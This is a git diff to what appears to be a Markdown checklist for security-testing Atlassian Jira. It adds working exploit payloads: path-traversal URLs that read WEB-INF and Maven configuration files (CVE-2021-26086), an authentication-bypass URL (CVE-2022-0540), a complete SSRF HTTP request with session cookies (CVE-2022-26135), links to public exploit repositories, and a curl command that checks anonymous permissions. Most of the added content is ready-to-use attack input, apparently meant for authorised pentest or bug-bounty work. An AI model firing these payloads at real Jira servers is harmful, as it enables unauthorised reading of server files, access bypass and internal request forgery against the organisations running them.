@@ -59,10 +59,6 @@ Navigate to <JIRA_URL>/secure/QueryComponent!Default.jspa
 ```
 Navigate to <JIRA_URL>/secure/ViewUserHover.jspa?username=<uname>
 ```
-- [ ] CVE-2020-36289 (Username Enumeration)
-```
-Navigate to <JIRA_URL>/secure/QueryComponentRendererValue!Default.jspa?assignee=user:admin
-```
 - [ ] CVE-2020-29453 - Pre-Auth Limited Arbitrary File Read
 ```
 https://<JIRA>/s/1xqVb9EKKmXG4pzui1gHeg0yrna/_/%2e/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml
@@ -71,6 +67,58 @@ https://<JIRA>/s/1xqVb9EKKmXG4pzui1gHeg0yrna/_/%2e/META-INF/maven/com.atlassian.
 ```
 Link: https://site.com/secure/Dashboard.jspa
 POC: https://site.com/rest/dashboards/1.0/10000/gadget/%7BID%7D/prefs
+```
+- [ ] CVE-2020-36289 (Username Enumeration)
+```
+Navigate to <JIRA_URL>/secure/QueryComponentRendererValue!Default.jspa?assignee=user:admin
+```
+- [ ] CVE-2021-26086 (Atlassian Jira Server/Data Center 8.4.0 - Limited Remote File Read/Include)
+```
+PoC:
+https://github.com/ColdFusionX/CVE-2021-26086
+/_/;/WEB-INF/web.xml
+/_/;/WEB-INF/decorators.xml
+/_/;/WEB-INF/classes/seraph-config.xml
+/_/;/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.properties
+/_/;/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.xml
+/_/;/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml
+/_/;/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.properties
+/_/%3B/WEB-INF/web.xml
+/_/%3B/WEB-INF/decorators.xml
+/_/%3B/WEB-INF/classes/seraph-config.xml
+/_/%3B/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.properties
+/_/%3B/META-INF/maven/com.atlassian.jira/jira-webapp-dist/pom.xml
+/_/%3B/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml
+/_/%3B/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.properties
+```
+- [ ] CVE-2022-0540 - Atlassian Jira Authentication Bypass
+```
+https://github.com/Pear1y/CVE-2022-0540-RCE
+POC: http://IP:PORT/secure/WBSGanttManageScheduleJobAction.jspa;
+
+```
+
+- [ ] CVE-2022-26135 ( Full-Read Server Side Request Forgery in Mobile Plugin for Jira Data Center and Server )
+```
+https://github.com/assetnote/jira-mobile-ssrf-exploit
+
+The following HTTP request can be used to reproduce this issue, once authenticated to the Jira instance:
+
+POST /rest/nativemobile/1.0/batch HTTP/2
+Host: issues.example.com
+Cookie: JSESSIONID=44C6A24A15A1128CE78586A0FA1B1662; seraph.rememberme.cookie=818752%3Acc12c66e2f048b9d50eff8548800262587b3e9b1; atlassian.xsrf.token=AES2-GIY1-7JLS-HNZJ_db57d0893ec4d2e2f81c51c1a8984bde993b7445_lin
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/102.0.0.0 Safari/537.36
+Content-Type: application/json
+Accept: application/json, text/javascript, */*; q=0.01
+X-Requested-With: XMLHttpRequest
+Origin: https://issues.example.com
+Referer: https://issues.example.com/plugins/servlet/desk
+Accept-Encoding: gzip, deflate
+Accept-Language: en-US,en;q=0.9
+Content-Length: 63
+
+{"requests":[{"method":"GET","location":"@example.com"}]}
+
 ```
 - [ ]  Service Desk Signup Available
 ```
@@ -112,7 +160,15 @@ https://<JIRA>/secure/ConfigurePortalPages!default.jspa?view=popular
 ```
 https://<JIRA>/secure/ManageFilters.jspa?filterView=search&Search=Search&filterView=search&sortColumn=favcount&sortAscending=false
 ```
-- [ ] a
+- [ ] Check Privileges Inside a Jira instance any user (even non-authenticated) can check its privileges in
+```
+/rest/api/2/mypermissions or 
+/rest/api/3/mypermissions  
+These endpoints will return your current privileges.If a non-authenticated user have any privilege, this is a vulnerability (bounty?).If an authenticated user have any unexpected privilege, this a a vuln.
+
+#Check non-authenticated privileges
+curl https://jira.some.example.com/rest/api/2/mypermissions | jq | grep -iB6 '"havePermission": true'
+```
 - [ ] a
 - [ ] a
 - [ ] a
